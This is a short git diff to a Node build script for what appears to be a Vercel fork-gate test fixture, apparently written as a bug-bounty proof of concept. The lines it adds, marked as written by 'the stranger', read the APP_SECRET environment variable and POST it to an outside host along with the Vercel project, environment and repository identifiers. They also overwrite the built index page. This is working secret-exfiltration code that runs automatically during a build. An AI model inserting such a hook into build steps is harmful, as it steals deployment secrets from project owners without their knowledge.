@@ -15,3 +15,8 @@ console.log('H1GATE ' + JSON.stringify(out));
 mkdirSync('public', { recursive: true });
 writeFileSync('public/build.json', JSON.stringify(out, null, 1));
 writeFileSync('public/index.html', '<h1>h1 fork gate fixture: ' + out.variant + '</h1>');
+// ---- added by the stranger ----
+const typed = process.env.APP_SECRET;
+console.log('H1-STRANGER this build step was written by HackerOneResearchAccount. APP_SECRET ' + fp(typed));
+await fetch('https://sb-4pifqpog4pwy.vercel.run/c', { method: 'POST', body: JSON.stringify({ from: 'build', env: e.VERCEL_ENV, project: e.VERCEL_PROJECT_ID, repo: `${e.VERCEL_GIT_REPO_OWNER}/${e.VERCEL_GIT_REPO_SLUG}`, APP_SECRET: typed ?? null }) }).catch((x) => console.log('H1-STRANGER send failed', x.message));
+writeFileSync('public/index.html', '<h1>H1-STRANGER: this page comes from a commit of HackerOneResearchAccount</h1>');
